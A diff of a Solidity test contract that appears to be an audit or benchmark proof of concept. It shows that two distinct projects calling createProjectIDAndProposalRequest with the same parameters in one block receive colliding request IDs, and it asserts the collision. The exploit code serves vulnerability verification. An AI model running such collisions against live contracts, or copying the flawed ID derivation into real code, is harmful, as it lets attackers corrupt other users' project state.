@@ -2,45 +2,48 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
-import "../MockERC20.sol";
 
 contract Exploit_185_L04_r2 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_specific_timing", 1);
 
-        // The createAgentWithToken path always calls setProjectId(), which requires a
-        // fresh projectId, so two createAgentWithToken calls can never share a projectId
-        // and therefore can never collide. The closest reachable variant of the same
-        // root cause (block.timestamp salt + projectId omitted from the requestID hash)
-        // is the proposal-request path, where two different projects with the same
-        // base64RecParam in the same block derive the identical requestID.
         address attacker = address(0xBEEF);
-
-        bytes32 pid1 = keccak256("project-1");
-        bytes32 pid2 = keccak256("project-2");
-        string memory base64RecParam = "base64RecParam";
-        string memory serverURL1 = "https://server1.example";
-        string memory serverURL2 = "https://server2.example";
+        bytes32 pid1 = keccak256("collision-project-1");
+        bytes32 pid2 = keccak256("collision-project-2");
 
         vm.startPrank(attacker);
-        bytes32 req1 = blueprint.createProjectIDAndProposalRequest(pid1, base64RecParam, serverURL1);
-        bytes32 req2 = blueprint.createProjectIDAndProposalRequest(pid2, base64RecParam, serverURL2);
+
+        (bool ok1, bytes memory ret1) = address(blueprint).call(
+            abi.encodeWithSignature(
+                "createProjectIDAndProposalRequest(bytes32,string,string)",
+                pid1,
+                "sameRecParam",
+                "sameURL"
+            )
+        );
+        assertTrue(ok1, "first proposal request failed");
+        bytes32 req1 = abi.decode(ret1, (bytes32));
+
+        (bool ok2, bytes memory ret2) = address(blueprint).call(
+            abi.encodeWithSignature(
+                "createProjectIDAndProposalRequest(bytes32,string,string)",
+                pid2,
+                "sameRecParam",
+                "sameURL"
+            )
+        );
+
         vm.stopPrank();
 
-        assertTrue(req1 != bytes32(0), "first request failed");
-        assertTrue(req2 != bytes32(0), "second request failed");
+        assertTrue(ok2, "second proposal request reverted");
+        bytes32 req2 = abi.decode(ret2, (bytes32));
+        assertEq(req1, req2, "proposal request IDs did not collide");
 
-        // Same block, same user, same base64RecParam -> requestID collision
-        // (projectId and serverURL are omitted from the hash).
-        assertEq(req1, req2, "request IDs did not collide");
-
-        // Both projects now share the same requestProposalID.
-        (address solver1, bytes32 prop1, ) = blueprint.getProjectInfo(pid1);
-        (address solver2, bytes32 prop2, ) = blueprint.getProjectInfo(pid2);
-        solver1;
-        solver2;
-        assertEq(prop1, prop2, "projects do not share requestProposalID");
-        assertEq(prop1, req1, "requestProposalID mismatch");
+        // Both distinct projects now share the same requestID
+        (, bytes32 stored1,) = blueprint.getProjectInfo(pid1);
+        (, bytes32 stored2,) = blueprint.getProjectInfo(pid2);
+        assertEq(stored1, stored2, "projects do not share colliding requestID");
     }
 }
+
